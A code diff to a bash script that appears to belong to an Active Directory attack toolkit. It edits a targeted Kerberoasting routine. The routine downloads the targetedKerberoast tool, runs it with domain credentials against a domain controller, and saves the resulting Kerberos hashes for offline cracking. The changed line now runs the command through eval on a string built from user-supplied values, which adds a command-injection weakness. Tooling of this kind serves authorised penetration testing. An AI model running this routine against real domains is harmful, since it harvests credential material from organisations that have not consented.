@@ -287,7 +287,7 @@ perform_rbcd_windows() {
 }
 
 perform_target_kerberoast() {
-    echo "Running Kerberoasting..."
+    echo "Running Target Kerberoasting..."
     local url="https://github.com/ShutdownRepo/targetedKerberoast/archive/refs/heads/main.zip"
     local targetedKerberoast_dir="targetedKerberoast"
     if [[ ! -d $targetedKerberoast_dir ]]; then
@@ -309,18 +309,19 @@ perform_target_kerberoast() {
         echo "DC IP address is not set. Please set it before running"
         return 1
     fi
-    if [[ -z $hash_file ]]; then
-        if [[ ! -z "$target_username" ]]; then
-            hash_file="hashes.kerberoast.$target_username"
-        else
-            hash_file="hashes.kerberoast.$domain.from_$username"
-        fi
-    elif [[ -f $hash_file ]]; then
+    if [[ ! -z "$target_username" ]]; then
+        hash_file="hashes.kerberoast.$target_username"
+    else
+        hash_file="hashes.kerberoast.$domain.from_$username"
+    fi    
+    if [[ -f $hash_file ]]; then
         echo "Hash file $hash_file already exists, skipping targetedKerberoast execution."
         return 0
     fi
     pushd "$targetedKerberoast_dir" || exit 1
-    python3 targetedKerberoast.py -v -d "$domain" -u "$username" -p "$password" --dc-ip "$dc_ip" -o "$hash_file" $request_user_option
+    local command="python3 targetedKerberoast.py -v -d \"$domain\" -u \"$username\" -p \"$password\" --dc-ip \"$dc_ip\" -o \"$hash_file\" $request_user_option"
+    echo "Running command: $command"
+    eval "$command"
     popd || exit 1
     if [[ -f "$targetedKerberoast_dir/$hash_file" ]]; then
         cp -f "$targetedKerberoast_dir/$hash_file" .
